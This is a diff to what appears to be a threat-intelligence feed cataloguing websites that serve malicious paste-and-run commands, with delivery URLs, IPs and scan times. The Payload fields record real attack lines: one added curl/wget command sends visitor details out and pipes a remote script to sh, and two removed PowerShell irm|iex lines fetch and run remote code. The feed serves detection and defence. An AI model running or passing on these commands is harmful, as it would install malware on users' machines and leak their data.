@@ -1,5 +1,30 @@
 [
   {
+    "UrlDomain": "leelabarani.com",
+    "DeliveryUrl": [
+      "cloflare-codes.beer",
+      "script.google.com",
+      "script-six-tawny.vercel.app"
+    ],
+    "PayloadUrl": [
+      "https://script-six-tawny.vercel.app/lin",
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/win",
+      "https://script-six-tawny.vercel.app/mac"
+    ],
+    "IP": [
+      "77.37.53.155"
+    ],
+    "Related": [],
+    "Payload": "curl -sL -d \"id=50398b29-c65a-4517-b204-a4afa09072b3&location=Europe%2FAmsterdam%20%7C%20en-US&siteUrl=https%3A%2F%2Fleelabarani[.]com%2F&os=Linux%20x86_64&lastVisitAt=2026-12-09T02%3A00%3A47.104Z&lastShellAt=2026-12-09T02%3A00%3A47.104Z\" \"https://script[.]google[.]com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec\" && wget -qO- 'https://script-six-tawny[.]vercel[.]app/lin' -L | sh",
+    "ResolvedDownloadUrl": [
+      "https://script.google.com/macros/s/AKfycbzs0vQRvI-2Bx4VUUCxUA4k64HdkiHicTmuK3y1MXAl7AgjPIWtRBZqH0v6EzzeuBaH/exec",
+      "https://script-six-tawny.vercel.app/lin"
+    ],
+    "ReportId": "cmxfheqsm018t0omlc2qvn2m0",
+    "ScannedAt": "2026-12-09T02:01:00.975000+00:00"
+  },
+  {
     "UrlDomain": "al-loaloah.com",
     "DeliveryUrl": [
       "script.google.com",
@@ -15126,43 +15151,5 @@
     ],
     "ReportId": "cmwvic5jb0enp0nmlyqy9objn",
     "ScannedAt": "2026-11-25T02:31:36.239000+00:00"
-  },
-  {
-    "UrlDomain": "expertseedbank.com",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/b8fd8c7cc531af4a"
-    ],
-    "IP": [
-      "141.193.213.10"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/b8fd8c7cc531af4a')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/b8fd8c7cc531af4a"
-    ],
-    "ReportId": "cmwvgde1d0elj0nmlvb8f17fw",
-    "ScannedAt": "2026-11-25T01:36:34.706000+00:00"
-  },
-  {
-    "UrlDomain": "coppkbr.ru",
-    "DeliveryUrl": [
-      "j7tracker.gb.net"
-    ],
-    "PayloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/a3d86f2e72d08c5e"
-    ],
-    "IP": [
-      "37.18.61.132"
-    ],
-    "Related": [],
-    "Payload": "(irm 'https://j7tracker[.]gb[.]net/8pchkbdes5/a3d86f2e72d08c5e')|iex",
-    "ResolvedDownloadUrl": [
-      "https://j7tracker.gb.net/8pchkbdes5/a3d86f2e72d08c5e"
-    ],
-    "ReportId": "cmwvgcc250ejp0nml79vyx8ba",
-    "ScannedAt": "2026-11-25T01:35:45.447000+00:00"
   }
 ]
